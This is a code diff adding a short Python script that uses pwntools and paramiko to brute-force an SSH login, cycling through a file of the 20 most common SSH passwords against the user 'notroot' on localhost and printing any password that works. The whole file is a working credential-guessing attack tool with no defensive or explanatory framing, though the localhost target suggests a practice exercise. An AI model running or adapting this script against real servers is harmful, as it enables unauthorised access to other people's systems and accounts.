@@ -1,0 +1,23 @@
+import paramiko.ssh_exception
+from pwn import *
+import paramiko
+
+host = "127.0.0.1"
+username = "notroot"
+password_file = "top-20-common-SSH-passwords.txt"
+max_attempts = sum(1 for _ in open(password_file))
+with open(password_file, "r") as password_list:
+    for i, password in enumerate(password_list):
+        password = password.strip("\n")
+        try:
+            print("[{}] Attempting password: '{}'!".format(i + 1, password))
+            response = ssh(host=host, user=username, password=password, timeout=1)
+            if response.connected():
+                print("[x] valid password found: '{}'!".format(password))
+                response.close()
+                break
+            response.close()
+        except paramiko.ssh_exception.AuthenticationException:
+            print("[x] Invalid Password!")
+        if i + 1 == max_attempts:
+            print("[x] All passwords have been tried, no valid credentials found.")
